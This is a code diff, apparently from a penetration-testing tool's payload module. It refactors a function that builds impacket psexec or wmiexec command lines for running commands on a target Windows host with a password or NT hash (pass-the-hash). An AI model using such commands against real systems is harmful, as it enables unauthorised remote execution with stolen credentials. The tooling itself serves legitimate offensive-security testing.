@@ -210,22 +210,18 @@ def _build_exec_cmd(cred, target_ip):
     domain = cred.get("domain", "WORKGROUP")
     nt_hash = cred.get("hash", "")
 
-    # Try impacket psexec first. Debian ships it as 'impacket-psexec', upstream
-    # as 'psexec.py'; accept either.
-    psexec = shutil.which("psexec.py") or shutil.which("impacket-psexec")
-    if psexec:
-        if nt_hash:
-            return [psexec, f"{domain}/{user}@{target_ip}", "-hashes", f":{nt_hash}"]
-        return [psexec, f"{domain}/{user}:{password}@{target_ip}"]
+    # Resolve impacket psexec, then wmiexec. Debian ships most of these only
+    # under the examples dir (run via python3), so use the shared resolver which
+    # returns a command-list prefix.
+    from payloads._impacket_helper import resolve_impacket
+    for toolname in ("psexec", "wmiexec"):
+        base = resolve_impacket(toolname)
+        if base:
+            if nt_hash:
+                return base + [f"{domain}/{user}@{target_ip}", "-hashes", f":{nt_hash}"]
+            return base + [f"{domain}/{user}:{password}@{target_ip}"]
 
-    # Fallback: impacket wmiexec (impacket-wmiexec / wmiexec.py)
-    wmiexec = shutil.which("wmiexec.py") or shutil.which("impacket-wmiexec")
-    if wmiexec:
-        if nt_hash:
-            return [wmiexec, f"{domain}/{user}@{target_ip}", "-hashes", f":{nt_hash}"]
-        return [wmiexec, f"{domain}/{user}:{password}@{target_ip}"]
-
-    # Fallback: smbclient
+    # No impacket available
     return None
 
 
